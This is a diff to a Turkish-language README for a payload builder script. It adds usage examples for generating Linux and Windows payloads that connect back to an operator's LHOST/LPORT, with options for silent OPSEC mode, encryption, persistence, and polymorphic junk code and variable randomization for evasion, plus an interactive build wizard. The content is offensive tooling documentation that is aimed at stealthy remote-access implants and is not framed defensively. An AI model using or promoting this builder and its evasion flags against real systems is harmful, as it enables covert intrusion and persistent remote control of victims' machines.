@@ -65,6 +65,9 @@ pip install -r requirements.txt
 # Standart Linux sessiz mod (OPSEC) payload üretimi
 python3 builder.py --lhost 192.168.1.50 --lport 4444 --os linux
 
+# Değişken randomizasyonu ve polimorfik junk kod ile gizlenmiş Linux payload
+python3 builder.py --lhost 10.0.0.5 --lport 4444 --os linux --randomize-vars --junk-code --junk-count 20
+
 # Debug / Test amaçlı logları açık Linux payload üretimi
 python3 builder.py --lhost 127.0.0.1 --lport 5099 --no-silent --crypto
 
@@ -75,8 +78,18 @@ python3 builder.py --lhost 10.0.0.5 --lport 8080 --os windows --crypto --persist
 python3 builder.py --help
 ```
 
-### 2. İnteraktif Menü Modu
+### 2. İnteraktif Menü Modu (Rich TUI & Wizard)
 
 ```bash
 python3 builder.py --interactive
+# veya
+python3 builder.py -i
 ```
+
+İnteraktif modda:
+- 🎨 Çift kenarlıklı stilize ASCII afiş
+- 📋 Menüden platform seçimi (Linux ELF / Windows EXE)
+- 🧙 Adım adım girdi alma sihirbazı (LHOST, LPORT, Feature Flags)
+- 📊 `rich.Table` ile derleme öncesi görsel yapılandırma özeti ve operatör onayı
+- ⏳ 5 adımlı canlı ilerleme çubuğu (`rich.progress.Progress`)
+- 🛡️ Değişken isim randomizasyonu ve junk code enjeksiyonu entegrasyonu
